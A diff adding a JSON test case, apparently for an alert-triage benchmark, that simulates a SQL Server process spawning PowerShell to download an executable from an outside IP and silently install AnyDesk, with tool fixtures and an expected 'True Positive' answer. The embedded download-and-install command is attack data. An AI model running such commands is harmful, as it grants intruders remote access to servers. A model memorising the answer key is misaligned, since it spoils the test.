@@ -1,0 +1,169 @@
+{
+ "name": "rat_anydesk_silent_install_server_tp",
+ "tags": [
+  "malicious"
+ ],
+ "why": "PowerShell downloads AnyDesk to ProgramData on a database server and installs it silently to start with Windows, after discovery alerts.",
+ "alert": {
+  "_id": "case-rat_anydesk_silent_install_server_tp",
+  "_source": {
+   "@timestamp": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.original_time": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.rule.rule_id": "6e1a2cc4-d260-11ed-8829-f661ea17fbcc",
+   "kibana.alert.rule.name": "First Time Seen Commonly Abused Remote Access Tool Execution",
+   "kibana.alert.rule.type": "eql",
+   "kibana.alert.severity": "medium",
+   "kibana.alert.risk_score": 47,
+   "kibana.alert.reason": "process event with process AnyDesk.exe, by SYSTEM on srv-db01 created medium alert First Time Seen Commonly Abused Remote Access Tool Execution.",
+   "kibana.alert.rule.threat": [
+    {
+     "framework": "MITRE ATT&CK",
+     "tactic": {
+      "name": "Command and Control"
+     },
+     "technique": []
+    }
+   ],
+   "host": {
+    "name": "srv-db01",
+    "os": {
+     "name": "Windows"
+    }
+   },
+   "process": {
+    "name": "AnyDesk.exe",
+    "executable": "C:\\ProgramData\\AnyDesk.exe",
+    "command_line": "C:\\ProgramData\\AnyDesk.exe --install C:\\ProgramData\\AnyDesk --start-with-win --silent",
+    "entity_id": "{RAT-2}",
+    "parent": {
+     "name": "powershell.exe",
+     "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "command_line": "powershell -ep bypass -c \"iwr http://45.137.21.9/a.exe -o C:\\ProgramData\\AnyDesk.exe; ...\"",
+     "entity_id": "{PARENT-0001}"
+    },
+    "code_signature": {
+     "trusted": true,
+     "subject_name": "philandro Software GmbH"
+    }
+   },
+   "user": {
+    "name": "SYSTEM"
+   },
+   "event": {
+    "category": [
+     "process"
+    ],
+    "type": [
+     "start"
+    ]
+   }
+  }
+ },
+ "fixtures": {
+  "get_process_tree": [
+   {
+    "match": {},
+    "result": {
+     "process": {
+      "process.name": "AnyDesk.exe",
+      "process.command_line": "C:\\ProgramData\\AnyDesk.exe --install C:\\ProgramData\\AnyDesk --start-with-win --silent",
+      "user.name": "SYSTEM"
+     },
+     "ancestors_oldest_last": [
+      {
+       "process.name": "powershell.exe",
+       "process.command_line": "powershell -ep bypass -c \"iwr http://45.137.21.9/a.exe -o C:\\ProgramData\\AnyDesk.exe; ...\"",
+       "user.name": "SYSTEM"
+      },
+      {
+       "process.name": "cmd.exe",
+       "process.command_line": "cmd.exe /c powershell -ep bypass -c ...",
+       "user.name": "SYSTEM"
+      },
+      {
+       "process.name": "sqlservr.exe",
+       "process.command_line": "\"C:\\Program Files\\Microsoft SQL Server\\MSSQL15\\MSSQL\\Binn\\sqlservr.exe\" -sMSSQLSERVER",
+       "user.name": "SYSTEM"
+      }
+     ],
+     "children": [
+      {
+       "process.name": "AnyDesk.exe",
+       "process.command_line": "C:\\ProgramData\\AnyDesk.exe --set-password",
+       "count": 1
+      }
+     ],
+     "children_total": 1,
+     "children_distinct": 1
+    }
+   }
+  ],
+  "get_baseline": [
+   {
+    "match": {},
+    "result": {
+     "scope": "all hosts",
+     "days": 30,
+     "total_executions": 1,
+     "distinct_hosts": 1,
+     "days_with_activity": 1,
+     "first_seen": "2026-11-18T09:14:07.000Z",
+     "last_seen": "2026-11-18T09:14:07.000Z",
+     "top_users": [
+      {
+       "value": "SYSTEM",
+       "count": 1
+      }
+     ],
+     "top_parents": [
+      {
+       "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+       "count": 1
+      }
+     ]
+    }
+   }
+  ],
+  "get_related_alerts": [
+   {
+    "match": {},
+    "result": {
+     "total_alerts": 4,
+     "distinct_rules": 3,
+     "rules": [
+      {
+       "rule": "First Time Seen Commonly Abused Remote Access Tool Execution",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Command and Control"
+       ]
+      },
+      {
+       "rule": "Whoami Process Activity",
+       "count": 2,
+       "severity": "low",
+       "tactics": [
+        "Discovery"
+       ]
+      },
+      {
+       "rule": "Command Shell Activity Started via RunDLL32",
+       "count": 1,
+       "severity": "low",
+       "tactics": [
+        "Execution"
+       ]
+      }
+     ],
+     "note": "includes the alert under investigation itself"
+    }
+   }
+  ]
+ },
+ "expected": {
+  "verdict": "True Positive",
+  "acceptable": [],
+  "must_escalate": true
+ }
+}
